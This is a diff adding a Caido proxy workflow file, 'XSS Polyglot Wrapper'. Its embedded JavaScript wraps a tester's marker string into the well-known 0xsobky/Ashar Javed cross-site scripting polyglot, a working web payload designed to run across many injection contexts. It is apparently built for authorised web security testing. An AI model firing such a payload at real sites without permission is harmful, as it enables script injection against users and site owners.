@@ -1,0 +1,92 @@
+{
+  "description": "Wraps your selected input/marker into a battle-tested XSS polyglot \u2014 a single payload crafted to execute across MANY injection contexts (HTML body, attributes, JS strings, comments) at once. Great for a first shot when you don't yet know the exact context.",
+  "edition": 2,
+  "graph": {
+    "edges": [
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 0
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 2
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 2
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      }
+    ],
+    "nodes": [
+      {
+        "alias": "convert_start",
+        "definition_id": "caido/convert-start",
+        "display": {
+          "x": 0,
+          "y": -10
+        },
+        "id": 0,
+        "inputs": [],
+        "name": "Convert Start",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "convert_end",
+        "definition_id": "caido/convert-end",
+        "display": {
+          "x": 0,
+          "y": 180
+        },
+        "id": 1,
+        "inputs": [
+          {
+            "alias": "data",
+            "value": {
+              "data": "$javascript.data",
+              "kind": "ref"
+            }
+          }
+        ],
+        "name": "Convert End",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "javascript",
+        "definition_id": "caido/code-js",
+        "display": {
+          "x": 0,
+          "y": 90
+        },
+        "id": 2,
+        "inputs": [
+          {
+            "alias": "data",
+            "value": {
+              "data": "$convert_start.data",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "code",
+            "value": {
+              "data": "/**\n * ============================================================================\n *  CONVERT WORKFLOW \u2014 XSS Polyglot Wrapper\n * ============================================================================\n *  WHAT IT DOES\n *    Wraps your selected input/marker into a battle-tested XSS polyglot \u2014 a\n *    single payload crafted to execute across MANY injection contexts (HTML\n *    body, attributes, JS strings, comments) at once. Great for a first shot\n *    when you don't yet know the exact context.\n *\n *    The famous 0xsobky/Ashar Javed polyglot is included and your marker is\n *    appended so you can spot the reflection.\n *\n *  HOW TO USE\n *    Convert workflow: Convert Start -> Javascript(this) -> Convert End.\n *    Select your marker text -> Convert -> XSS Polyglot. Paste the result into\n *    the parameter you're testing.\n *\n *  @param {BytesInput} input\n *  @param {SDK} sdk\n *  @returns {string}\n * ============================================================================\n */\nexport function run(input, sdk) {\n  const marker = (sdk.asString(input).trim() || \"cxss\").replace(/[^A-Za-z0-9_]/g, \"\").slice(0, 16) || \"cxss\";\n\n  // Ashar Javed / 0xsobky-style polyglot \u2014 executes in a wide range of contexts.\n  const polyglot =\n    `jaVasCript:/*-/*\\`/*\\\\\\`/*'/*\"/**/(/* */oNcliCk=alert(${JSON.stringify(marker)}) )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\\\x3csVg/<sVg/oNloAd=alert(${JSON.stringify(marker)})//>\\\\x3e`;\n\n  sdk.console.log(`XSS polyglot built with marker \"${marker}\". Search the response for \"${marker}\" and watch for alert().`);\n  return polyglot;\n}\n",
+              "kind": "string"
+            }
+          }
+        ],
+        "name": "Javascript",
+        "version": "0.1.0"
+      }
+    ]
+  },
+  "id": "d9528d9d-8721-4c09-aa16-57f9f6973502",
+  "kind": "convert",
+  "name": "XSS Polyglot Wrapper"
+}
